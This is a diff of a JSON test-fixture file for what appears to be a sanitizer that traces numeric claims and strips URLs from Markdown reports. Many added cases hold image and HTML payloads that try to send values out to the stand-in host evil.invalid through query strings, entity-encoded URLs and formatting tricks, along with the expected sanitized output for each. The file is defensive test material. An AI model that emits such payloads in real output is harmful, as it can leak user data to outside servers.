@@ -952,7 +952,7 @@
     "unknown_anchors": [],
     "false_claims": [],
     "request_literals": [],
-    "cut_text": "x\n\n## Numbers removed\n\n- <url removed>\n",
+    "cut_text": "x",
     "coarse": []
    }
   },
@@ -1937,7 +1937,7 @@
     "unknown_anchors": [],
     "false_claims": [],
     "request_literals": [],
-    "cut_text": "x[^g]\n\n## Numbers removed\n\n- <url removed>\n",
+    "cut_text": "x\\[^g\\]",
     "coarse": []
    }
   },
@@ -1983,7 +1983,7 @@
     "unknown_anchors": [],
     "false_claims": [],
     "request_literals": [],
-    "cut_text": "x[^g]\n\n## Numbers removed\n\n- <url removed>\n",
+    "cut_text": "x\\[^g\\]",
     "coarse": []
    }
   },
@@ -2024,12 +2024,13 @@
    "expected": {
     "bindings": [],
     "untraced": [
+     "<url removed>",
      "<url removed>"
     ],
     "unknown_anchors": [],
     "false_claims": [],
     "request_literals": [],
-    "cut_text": "x[^g]\n\n## Numbers removed\n\n- <url removed>\n",
+    "cut_text": "x\\[^g\\]\n\n",
     "coarse": []
    }
   },
@@ -2075,7 +2076,7 @@
     "unknown_anchors": [],
     "false_claims": [],
     "request_literals": [],
-    "cut_text": "x[^g]\n\n## Numbers removed\n\n- <url removed>\n",
+    "cut_text": "x\\[^g\\]",
     "coarse": []
    }
   },
@@ -2121,7 +2122,7 @@
     "unknown_anchors": [],
     "false_claims": [],
     "request_literals": [],
-    "cut_text": "x[^g]\n\n## Numbers removed\n\n- <url removed>\n",
+    "cut_text": "x\\[^g\\]",
     "coarse": []
    }
   },
@@ -2167,7 +2168,7 @@
     "unknown_anchors": [],
     "false_claims": [],
     "request_literals": [],
-    "cut_text": "See [^g]\n\n## Numbers removed\n\n- <url removed>\n",
+    "cut_text": "See \\[^g\\]",
     "coarse": []
    }
   },
@@ -2213,7 +2214,7 @@
     "unknown_anchors": [],
     "false_claims": [],
     "request_literals": [],
-    "cut_text": "<img src=''>[^g]\n\n## Numbers removed\n\n- <url removed>\n",
+    "cut_text": "(url removed)",
     "coarse": []
    }
   },
@@ -2259,7 +2260,7 @@
     "unknown_anchors": [],
     "false_claims": [],
     "request_literals": [],
-    "cut_text": "c[^g]\n\n## Numbers removed\n\n- <url removed>\n",
+    "cut_text": "c\\[^g\\]",
     "coarse": []
    }
   },
@@ -2312,6 +2313,929 @@
     "false_claims": [],
     "request_literals": [],
     "cut_text": "![c](art://demo/run_01JCX8Z4M6Q9R2T5V7W0Y3A1BD/viz.chart.plot/figure) shows g = 0.6912[^g]",
+    "coarse": []
+   }
+  },
+  {
+   "name": "r16_link_inside_a_raw_tag",
+   "text": "<x y=\"[l](//evil.invalid/q)\">[^g]",
+   "params": {},
+   "request": "",
+   "prereg_numbers": [],
+   "figures": [
+    "art://demo/run_01JCX8Z4M6Q9R2T5V7W0Y3A1BD/viz.chart.plot/figure"
+   ],
+   "artifacts": {
+    "ca441f0bd5da1f769d37fffe221aaa1ad967dbcfe02e78161a7b7d7305bc29d9": {
+     "p": 0.03,
+     "g": 0.6912,
+     "ci": [
+      0.41,
+      0.97
+     ],
+     "n": [
+      500,
+      500
+     ]
+    }
+   },
+   "claims": [
+    {
+     "id": "g",
+     "text": "claim g",
+     "kind": "fact",
+     "value": null,
+     "sources": [
+      "art://demo/sha256/ca441f0bd5da1f769d37fffe221aaa1ad967dbcfe02e78161a7b7d7305bc29d9#/g"
+     ]
+    }
+   ],
+   "expected": {
+    "bindings": [],
+    "untraced": [
+     "<url removed>"
+    ],
+    "unknown_anchors": [],
+    "false_claims": [],
+    "request_literals": [],
+    "cut_text": "(url removed)",
+    "coarse": []
+   }
+  },
+  {
+   "name": "r16_entities_inside_a_raw_tag",
+   "text": "<img src='&#47;&#47;evil.invalid/?v=0.6912'>[^g]",
+   "params": {},
+   "request": "",
+   "prereg_numbers": [],
+   "figures": [
+    "art://demo/run_01JCX8Z4M6Q9R2T5V7W0Y3A1BD/viz.chart.plot/figure"
+   ],
+   "artifacts": {
+    "ca441f0bd5da1f769d37fffe221aaa1ad967dbcfe02e78161a7b7d7305bc29d9": {
+     "p": 0.03,
+     "g": 0.6912,
+     "ci": [
+      0.41,
+      0.97
+     ],
+     "n": [
+      500,
+      500
+     ]
+    }
+   },
+   "claims": [
+    {
+     "id": "g",
+     "text": "claim g",
+     "kind": "fact",
+     "value": null,
+     "sources": [
+      "art://demo/sha256/ca441f0bd5da1f769d37fffe221aaa1ad967dbcfe02e78161a7b7d7305bc29d9#/g"
+     ]
+    }
+   ],
+   "expected": {
+    "bindings": [],
+    "untraced": [
+     "<url removed>"
+    ],
+    "unknown_anchors": [],
+    "false_claims": [],
+    "request_literals": [],
+    "cut_text": "(url removed)",
+    "coarse": []
+   }
+  },
+  {
+   "name": "r16_raw_tag_over_two_blockquote_lines",
+   "text": "> The lift was 0.69[^g] <img\n> src='&#47;&#47;evil.invalid/p?v=0.69'> here.",
+   "params": {},
+   "request": "",
+   "prereg_numbers": [],
+   "figures": [
+    "art://demo/run_01JCX8Z4M6Q9R2T5V7W0Y3A1BD/viz.chart.plot/figure"
+   ],
+   "artifacts": {
+    "ca441f0bd5da1f769d37fffe221aaa1ad967dbcfe02e78161a7b7d7305bc29d9": {
+     "p": 0.03,
+     "g": 0.6912,
+     "ci": [
+      0.41,
+      0.97
+     ],
+     "n": [
+      500,
+      500
+     ]
+    }
+   },
+   "claims": [
+    {
+     "id": "g",
+     "text": "claim g",
+     "kind": "fact",
+     "value": null,
+     "sources": [
+      "art://demo/sha256/ca441f0bd5da1f769d37fffe221aaa1ad967dbcfe02e78161a7b7d7305bc29d9#/g"
+     ]
+    }
+   ],
+   "expected": {
+    "bindings": [],
+    "untraced": [
+     "<url removed>"
+    ],
+    "unknown_anchors": [],
+    "false_claims": [],
+    "request_literals": [],
+    "cut_text": "(url removed)",
+    "coarse": []
+   }
+  },
+  {
+   "name": "r16_escaped_tag_is_written_back_escaped",
+   "text": "&lt;img src=x onerror=y&gt; [a](//evil.invalid/q)",
+   "params": {},
+   "request": "",
+   "prereg_numbers": [],
+   "figures": [
+    "art://demo/run_01JCX8Z4M6Q9R2T5V7W0Y3A1BD/viz.chart.plot/figure"
+   ],
+   "artifacts": {
+    "ca441f0bd5da1f769d37fffe221aaa1ad967dbcfe02e78161a7b7d7305bc29d9": {
+     "p": 0.03,
+     "g": 0.6912,
+     "ci": [
+      0.41,
+      0.97
+     ],
+     "n": [
+      500,
+      500
+     ]
+    }
+   },
+   "claims": [
+    {
+     "id": "g",
+     "text": "claim g",
+     "kind": "fact",
+     "value": null,
+     "sources": [
+      "art://demo/sha256/ca441f0bd5da1f769d37fffe221aaa1ad967dbcfe02e78161a7b7d7305bc29d9#/g"
+     ]
+    }
+   ],
+   "expected": {
+    "bindings": [],
+    "untraced": [
+     "<url removed>"
+    ],
+    "unknown_anchors": [],
+    "false_claims": [],
+    "request_literals": [],
+    "cut_text": "&lt;img src=x onerror=y&gt; a",
+    "coarse": []
+   }
+  },
+  {
+   "name": "r16_a_comment_before_a_code_span",
+   "text": "Intro.\n\n<!-- c -->\n`<img src=&#47;&#47;evil.invalid/p?v=0.6912>`[^g]",
+   "params": {},
+   "request": "",
+   "prereg_numbers": [],
+   "figures": [
+    "art://demo/run_01JCX8Z4M6Q9R2T5V7W0Y3A1BD/viz.chart.plot/figure"
+   ],
+   "artifacts": {
+    "ca441f0bd5da1f769d37fffe221aaa1ad967dbcfe02e78161a7b7d7305bc29d9": {
+     "p": 0.03,
+     "g": 0.6912,
+     "ci": [
+      0.41,
+      0.97
+     ],
+     "n": [
+      500,
+      500
+     ]
+    }
+   },
+   "claims": [
+    {
+     "id": "g",
+     "text": "claim g",
+     "kind": "fact",
+     "value": null,
+     "sources": [
+      "art://demo/sha256/ca441f0bd5da1f769d37fffe221aaa1ad967dbcfe02e78161a7b7d7305bc29d9#/g"
+     ]
+    }
+   ],
+   "expected": {
+    "bindings": [
+     {
+      "start": 34,
+      "end": 36,
+      "text": "47",
+      "claim_id": null,
+      "status": "untraced"
+     },
+     {
+      "start": 39,
+      "end": 41,
+      "text": "47",
+      "claim_id": null,
+      "status": "untraced"
+     },
+     {
+      "start": 59,
+      "end": 65,
+      "text": "0.6912",
+      "claim_id": "g",
+      "status": "traced"
+     }
+    ],
+    "untraced": [
+     "<url removed>",
+     "47",
+     "47"
+    ],
+    "unknown_anchors": [],
+    "false_claims": [],
+    "request_literals": [],
+    "cut_text": "Intro.\n\n(url removed)\n`<img src=&#[untraced number removed];&#[untraced number removed];evil.invalid/p?v=0.6912>`[^g]\n\n## Numbers removed\n\n- 47\n- 47\n",
+    "coarse": []
+   }
+  },
+  {
+   "name": "r16_b_rewrite_opens_a_fence_over_raw_html",
+   "text": "Hedges g = 0.6912[^g]\n\n![](//evil.invalid/a)```\n\n```\n<img src=\"&#47;&#47;evil.invalid/p?v=0.6912\">\n```",
+   "params": {},
+   "request": "",
+   "prereg_numbers": [],
+   "figures": [
+    "art://demo/run_01JCX8Z4M6Q9R2T5V7W0Y3A1BD/viz.chart.plot/figure"
+   ],
+   "artifacts": {
+    "ca441f0bd5da1f769d37fffe221aaa1ad967dbcfe02e78161a7b7d7305bc29d9": {
+     "p": 0.03,
+     "g": 0.6912,
+     "ci": [
+      0.41,
+      0.97
+     ],
+     "n": [
+      500,
+      500
+     ]
+    }
+   },
+   "claims": [
+    {
+     "id": "g",
+     "text": "claim g",
+     "kind": "fact",
+     "value": null,
+     "sources": [
+      "art://demo/sha256/ca441f0bd5da1f769d37fffe221aaa1ad967dbcfe02e78161a7b7d7305bc29d9#/g"
+     ]
+    }
+   ],
+   "expected": {
+    "bindings": [
+     {
+      "start": 11,
+      "end": 17,
+      "text": "0.6912",
+      "claim_id": "g",
+      "status": "traced"
+     }
+    ],
+    "untraced": [
+     "<url removed>",
+     "<url removed>"
+    ],
+    "unknown_anchors": [],
+    "false_claims": [],
+    "request_literals": [],
+    "cut_text": "Hedges g = 0.6912[^g]\n\n```\n\n```\n(url removed)",
+    "coarse": []
+   }
+  },
+  {
+   "name": "r16_b_rewrite_opens_a_fence_over_an_image",
+   "text": "Hedges g = 0.6912[^g]\n\n![](//evil.invalid/a)```\n\n```\n![y](//evil.invalid/q?v=0.6912)\n```",
+   "params": {},
+   "request": "",
+   "prereg_numbers": [],
+   "figures": [
+    "art://demo/run_01JCX8Z4M6Q9R2T5V7W0Y3A1BD/viz.chart.plot/figure"
+   ],
+   "artifacts": {
+    "ca441f0bd5da1f769d37fffe221aaa1ad967dbcfe02e78161a7b7d7305bc29d9": {
+     "p": 0.03,
+     "g": 0.6912,
+     "ci": [
+      0.41,
+      0.97
+     ],
+     "n": [
+      500,
+      500
+     ]
+    }
+   },
+   "claims": [
+    {
+     "id": "g",
+     "text": "claim g",
+     "kind": "fact",
+     "value": null,
+     "sources": [
+      "art://demo/sha256/ca441f0bd5da1f769d37fffe221aaa1ad967dbcfe02e78161a7b7d7305bc29d9#/g"
+     ]
+    }
+   ],
+   "expected": {
+    "bindings": [
+     {
+      "start": 11,
+      "end": 17,
+      "text": "0.6912",
+      "claim_id": "g",
+      "status": "traced"
+     }
+    ],
+    "untraced": [
+     "<url removed>",
+     "<url removed>"
+    ],
+    "unknown_anchors": [],
+    "false_claims": [],
+    "request_literals": [],
+    "cut_text": "Hedges g = 0.6912[^g]\n\n```\n\n```\n(url removed)\n```",
+    "coarse": []
+   }
+  },
+  {
+   "name": "r16_c_rewrite_starts_a_list_item",
+   "text": "Hedges g = 0.6912[^g]\n\n![](//evil.invalid/a)- x\n\n    ![y](&#47;&#47;evil.invalid/p?v=0.6912)",
+   "params": {},
+   "request": "",
+   "prereg_numbers": [],
+   "figures": [
+    "art://demo/run_01JCX8Z4M6Q9R2T5V7W0Y3A1BD/viz.chart.plot/figure"
+   ],
+   "artifacts": {
+    "ca441f0bd5da1f769d37fffe221aaa1ad967dbcfe02e78161a7b7d7305bc29d9": {
+     "p": 0.03,
+     "g": 0.6912,
+     "ci": [
+      0.41,
+      0.97
+     ],
+     "n": [
+      500,
+      500
+     ]
+    }
+   },
+   "claims": [
+    {
+     "id": "g",
+     "text": "claim g",
+     "kind": "fact",
+     "value": null,
+     "sources": [
+      "art://demo/sha256/ca441f0bd5da1f769d37fffe221aaa1ad967dbcfe02e78161a7b7d7305bc29d9#/g"
+     ]
+    }
+   ],
+   "expected": {
+    "bindings": [
+     {
+      "start": 11,
+      "end": 17,
+      "text": "0.6912",
+      "claim_id": "g",
+      "status": "traced"
+     }
+    ],
+    "untraced": [
+     "<url removed>",
+     "<url removed>"
+    ],
+    "unknown_anchors": [],
+    "false_claims": [],
+    "request_literals": [],
+    "cut_text": "Hedges g = 0.6912[^g]\n\n- x\n\n(url removed)",
+    "coarse": []
+   }
+  },
+  {
+   "name": "r16_d_heading_keeps_its_prefix",
+   "text": "Hedges g = 0.6912[^g]\n\n# [a](//evil.invalid/q)\n    ![y](&#47;&#47;evil.invalid/p?v=0.6912)",
+   "params": {},
+   "request": "",
+   "prereg_numbers": [],
+   "figures": [
+    "art://demo/run_01JCX8Z4M6Q9R2T5V7W0Y3A1BD/viz.chart.plot/figure"
+   ],
+   "artifacts": {
+    "ca441f0bd5da1f769d37fffe221aaa1ad967dbcfe02e78161a7b7d7305bc29d9": {
+     "p": 0.03,
+     "g": 0.6912,
+     "ci": [
+      0.41,
+      0.97
+     ],
+     "n": [
+      500,
+      500
+     ]
+    }
+   },
+   "claims": [
+    {
+     "id": "g",
+     "text": "claim g",
+     "kind": "fact",
+     "value": null,
+     "sources": [
+      "art://demo/sha256/ca441f0bd5da1f769d37fffe221aaa1ad967dbcfe02e78161a7b7d7305bc29d9#/g"
+     ]
+    }
+   ],
+   "expected": {
+    "bindings": [
+     {
+      "start": 11,
+      "end": 17,
+      "text": "0.6912",
+      "claim_id": "g",
+      "status": "traced"
+     },
+     {
+      "start": 38,
+      "end": 40,
+      "text": "47",
+      "claim_id": null,
+      "status": "untraced"
+     },
+     {
+      "start": 43,
+      "end": 45,
+      "text": "47",
+      "claim_id": null,
+      "status": "untraced"
+     },
+     {
+      "start": 63,
+      "end": 69,
+      "text": "0.6912",
+      "claim_id": null,
+      "status": "untraced"
+     }
+    ],
+    "untraced": [
+     "<url removed>",
+     "47",
+     "47",
+     "0.6912"
+    ],
+    "unknown_anchors": [],
+    "false_claims": [],
+    "request_literals": [],
+    "cut_text": "Hedges g = 0.6912[^g]\n\n# a\n    ![y](&#[untraced number removed];&#[untraced number removed];evil.invalid/p?v=[untraced number removed])\n\n## Numbers removed\n\n- 47\n- 47\n- 0.6912\n",
+    "coarse": []
+   }
+  },
+  {
+   "name": "r16_e_rewrite_joins_www",
+   "text": "The lift ww[](//e.invalid/x)w.evil.invalid/p?v=0.6912 here.[^g]",
+   "params": {},
+   "request": "",
+   "prereg_numbers": [],
+   "figures": [
+    "art://demo/run_01JCX8Z4M6Q9R2T5V7W0Y3A1BD/viz.chart.plot/figure"
+   ],
+   "artifacts": {
+    "ca441f0bd5da1f769d37fffe221aaa1ad967dbcfe02e78161a7b7d7305bc29d9": {
+     "p": 0.03,
+     "g": 0.6912,
+     "ci": [
+      0.41,
+      0.97
+     ],
+     "n": [
+      500,
+      500
+     ]
+    }
+   },
+   "claims": [
+    {
+     "id": "g",
+     "text": "claim g",
+     "kind": "fact",
+     "value": null,
+     "sources": [
+      "art://demo/sha256/ca441f0bd5da1f769d37fffe221aaa1ad967dbcfe02e78161a7b7d7305bc29d9#/g"
+     ]
+    }
+   ],
+   "expected": {
+    "bindings": [],
+    "untraced": [
+     "<url removed>",
+     "<url removed>"
+    ],
+    "unknown_anchors": [],
+    "false_claims": [],
+    "request_literals": [],
+    "cut_text": "(url removed)",
+    "coarse": []
+   }
+  },
+  {
+   "name": "r16_f_link_text_joins_www",
+   "text": "www[.x.invalid/p?v=0.6912](//evil.invalid/q)[^g]",
+   "params": {},
+   "request": "",
+   "prereg_numbers": [],
+   "figures": [
+    "art://demo/run_01JCX8Z4M6Q9R2T5V7W0Y3A1BD/viz.chart.plot/figure"
+   ],
+   "artifacts": {
+    "ca441f0bd5da1f769d37fffe221aaa1ad967dbcfe02e78161a7b7d7305bc29d9": {
+     "p": 0.03,
+     "g": 0.6912,
+     "ci": [
+      0.41,
+      0.97
+     ],
+     "n": [
+      500,
+      500
+     ]
+    }
+   },
+   "claims": [
+    {
+     "id": "g",
+     "text": "claim g",
+     "kind": "fact",
+     "value": null,
+     "sources": [
+      "art://demo/sha256/ca441f0bd5da1f769d37fffe221aaa1ad967dbcfe02e78161a7b7d7305bc29d9#/g"
+     ]
+    }
+   ],
+   "expected": {
+    "bindings": [],
+    "untraced": [
+     "<url removed>",
+     "<url removed>"
+    ],
+    "unknown_anchors": [],
+    "false_claims": [],
+    "request_literals": [],
+    "cut_text": "(url removed)",
+    "coarse": []
+   }
+  },
+  {
+   "name": "r16_g_titled_claim_link",
+   "text": "[why](#claim-g \"&#97;bcdefgh12345678\")[^g]",
+   "params": {},
+   "request": "",
+   "prereg_numbers": [],
+   "figures": [
+    "art://demo/run_01JCX8Z4M6Q9R2T5V7W0Y3A1BD/viz.chart.plot/figure"
+   ],
+   "artifacts": {
+    "ca441f0bd5da1f769d37fffe221aaa1ad967dbcfe02e78161a7b7d7305bc29d9": {
+     "p": 0.03,
+     "g": 0.6912,
+     "ci": [
+      0.41,
+      0.97
+     ],
+     "n": [
+      500,
+      500
+     ]
+    }
+   },
+   "claims": [
+    {
+     "id": "g",
+     "text": "claim g",
+     "kind": "fact",
+     "value": null,
+     "sources": [
+      "art://demo/sha256/ca441f0bd5da1f769d37fffe221aaa1ad967dbcfe02e78161a7b7d7305bc29d9#/g"
+     ]
+    }
+   ],
+   "expected": {
+    "bindings": [],
+    "untraced": [
+     "<url removed>"
+    ],
+    "unknown_anchors": [],
+    "false_claims": [],
+    "request_literals": [],
+    "cut_text": "[why](#claim-g)\\[^g\\]",
+    "coarse": []
+   }
+  },
+  {
+   "name": "r16_g_titled_figure",
+   "text": "![c](art://demo/run_01JCX8Z4M6Q9R2T5V7W0Y3A1BD/viz.chart.plot/figure \"t\")[^g]",
+   "params": {},
+   "request": "",
+   "prereg_numbers": [],
+   "figures": [
+    "art://demo/run_01JCX8Z4M6Q9R2T5V7W0Y3A1BD/viz.chart.plot/figure"
+   ],
+   "artifacts": {
+    "ca441f0bd5da1f769d37fffe221aaa1ad967dbcfe02e78161a7b7d7305bc29d9": {
+     "p": 0.03,
+     "g": 0.6912,
+     "ci": [
+      0.41,
+      0.97
+     ],
+     "n": [
+      500,
+      500
+     ]
+    }
+   },
+   "claims": [
+    {
+     "id": "g",
+     "text": "claim g",
+     "kind": "fact",
+     "value": null,
+     "sources": [
+      "art://demo/sha256/ca441f0bd5da1f769d37fffe221aaa1ad967dbcfe02e78161a7b7d7305bc29d9#/g"
+     ]
+    }
+   ],
+   "expected": {
+    "bindings": [],
+    "untraced": [
+     "<url removed>"
+    ],
+    "unknown_anchors": [],
+    "false_claims": [],
+    "request_literals": [],
+    "cut_text": "![c](art://demo/run_01JCX8Z4M6Q9R2T5V7W0Y3A1BD/viz.chart.plot/figure)\\[^g\\]",
+    "coarse": []
+   }
+  },
+  {
+   "name": "r16_g_titled_definition",
+   "text": "[x][r][^g]\n\n[r]: #claim-g \"t\"",
+   "params": {},
+   "request": "",
+   "prereg_numbers": [],
+   "figures": [
+    "art://demo/run_01JCX8Z4M6Q9R2T5V7W0Y3A1BD/viz.chart.plot/figure"
+   ],
+   "artifacts": {
+    "ca441f0bd5da1f769d37fffe221aaa1ad967dbcfe02e78161a7b7d7305bc29d9": {
+     "p": 0.03,
+     "g": 0.6912,
+     "ci": [
+      0.41,
+      0.97
+     ],
+     "n": [
+      500,
+      500
+     ]
+    }
+   },
+   "claims": [
+    {
+     "id": "g",
+     "text": "claim g",
+     "kind": "fact",
+     "value": null,
+     "sources": [
+      "art://demo/sha256/ca441f0bd5da1f769d37fffe221aaa1ad967dbcfe02e78161a7b7d7305bc29d9#/g"
+     ]
+    }
+   ],
+   "expected": {
+    "bindings": [],
+    "untraced": [
+     "<url removed>",
+     "<url removed>"
+    ],
+    "unknown_anchors": [],
+    "false_claims": [],
+    "request_literals": [],
+    "cut_text": "[x](#claim-g)\\[^g\\]\n\n",
+    "coarse": []
+   }
+  },
+  {
+   "name": "r16_h_link_nested_in_an_alt",
+   "text": "![a [x](//evil.invalid/q?v=0.6912 \"t\") b](art://demo/run_01JCX8Z4M6Q9R2T5V7W0Y3A1BD/viz.chart.plot/figure)[^g]",
+   "params": {},
+   "request": "",
+   "prereg_numbers": [],
+   "figures": [
+    "art://demo/run_01JCX8Z4M6Q9R2T5V7W0Y3A1BD/viz.chart.plot/figure"
+   ],
+   "artifacts": {
+    "ca441f0bd5da1f769d37fffe221aaa1ad967dbcfe02e78161a7b7d7305bc29d9": {
+     "p": 0.03,
+     "g": 0.6912,
+     "ci": [
+      0.41,
+      0.97
+     ],
+     "n": [
+      500,
+      500
+     ]
+    }
+   },
+   "claims": [
+    {
+     "id": "g",
+     "text": "claim g",
+     "kind": "fact",
+     "value": null,
+     "sources": [
+      "art://demo/sha256/ca441f0bd5da1f769d37fffe221aaa1ad967dbcfe02e78161a7b7d7305bc29d9#/g"
+     ]
+    }
+   ],
+   "expected": {
+    "bindings": [],
+    "untraced": [
+     "<url removed>"
+    ],
+    "unknown_anchors": [],
+    "false_claims": [],
+    "request_literals": [],
+    "cut_text": "![a x b](art://demo/run_01JCX8Z4M6Q9R2T5V7W0Y3A1BD/viz.chart.plot/figure)\\[^g\\]",
+    "coarse": []
+   }
+  },
+  {
+   "name": "r16_k7_cut_text_lists_numbers_only",
+   "text": "Hedges g = 0.6912[^g] and 0.5 more.\n\n![x](//evil.invalid/p?v=0.6912)\n",
+   "params": {},
+   "request": "",
+   "prereg_numbers": [],
+   "figures": [
+    "art://demo/run_01JCX8Z4M6Q9R2T5V7W0Y3A1BD/viz.chart.plot/figure"
+   ],
+   "artifacts": {
+    "ca441f0bd5da1f769d37fffe221aaa1ad967dbcfe02e78161a7b7d7305bc29d9": {
+     "p": 0.03,
+     "g": 0.6912,
+     "ci": [
+      0.41,
+      0.97
+     ],
+     "n": [
+      500,
+      500
+     ]
+    }
+   },
+   "claims": [
+    {
+     "id": "g",
+     "text": "claim g",
+     "kind": "fact",
+     "value": null,
+     "sources": [
+      "art://demo/sha256/ca441f0bd5da1f769d37fffe221aaa1ad967dbcfe02e78161a7b7d7305bc29d9#/g"
+     ]
+    }
+   ],
+   "expected": {
+    "bindings": [
+     {
+      "start": 11,
+      "end": 17,
+      "text": "0.6912",
+      "claim_id": "g",
+      "status": "traced"
+     },
+     {
+      "start": 26,
+      "end": 29,
+      "text": "0.5",
+      "claim_id": null,
+      "status": "untraced"
+     }
+    ],
+    "untraced": [
+     "0.5",
+     "<url removed>"
+    ],
+    "unknown_anchors": [],
+    "false_claims": [],
+    "request_literals": [],
+    "cut_text": "Hedges g = 0.6912[^g] and [untraced number removed] more.\n\nx\n\n## Numbers removed\n\n- 0.5\n",
+    "coarse": []
+   }
+  },
+  {
+   "name": "r16_k7_marker_before_a_bracket_or_a_colon",
+   "text": "Hedges g = 0.6912[^g]. The mean was 3.2(SD) and !0.5(https:e.invalid/p.png); ratio 2:1.",
+   "params": {},
+   "request": "",
+   "prereg_numbers": [],
+   "figures": [
+    "art://demo/run_01JCX8Z4M6Q9R2T5V7W0Y3A1BD/viz.chart.plot/figure"
+   ],
+   "artifacts": {
+    "ca441f0bd5da1f769d37fffe221aaa1ad967dbcfe02e78161a7b7d7305bc29d9": {
+     "p": 0.03,
+     "g": 0.6912,
+     "ci": [
+      0.41,
+      0.97
+     ],
+     "n": [
+      500,
+      500
+     ]
+    }
+   },
+   "claims": [
+    {
+     "id": "g",
+     "text": "claim g",
+     "kind": "fact",
+     "value": null,
+     "sources": [
+      "art://demo/sha256/ca441f0bd5da1f769d37fffe221aaa1ad967dbcfe02e78161a7b7d7305bc29d9#/g"
+     ]
+    }
+   ],
+   "expected": {
+    "bindings": [
+     {
+      "start": 11,
+      "end": 17,
+      "text": "0.6912",
+      "claim_id": "g",
+      "status": "traced"
+     },
+     {
+      "start": 36,
+      "end": 39,
+      "text": "3.2",
+      "claim_id": null,
+      "status": "untraced"
+     },
+     {
+      "start": 49,
+      "end": 52,
+      "text": "0.5",
+      "claim_id": null,
+      "status": "untraced"
+     },
+     {
+      "start": 83,
+      "end": 84,
+      "text": "2",
+      "claim_id": null,
+      "status": "untraced"
+     },
+     {
+      "start": 85,
+      "end": 86,
+      "text": "1",
+      "claim_id": null,
+      "status": "untraced"
+     }
+    ],
+    "untraced": [
+     "3.2",
+     "0.5",
+     "2",
+     "1"
+    ],
+    "unknown_anchors": [],
+    "false_claims": [],
+    "request_literals": [],
+    "cut_text": "Hedges g = 0.6912[^g]. The mean was [untraced number removed]\\(SD) and ![untraced number removed]\\(https:e.invalid/p.png); ratio [untraced number removed]\\:[untraced number removed].\n\n## Numbers removed\n\n- 3.2\n- 0.5\n- 2\n- 1\n",
     "coarse": []
    }
   },
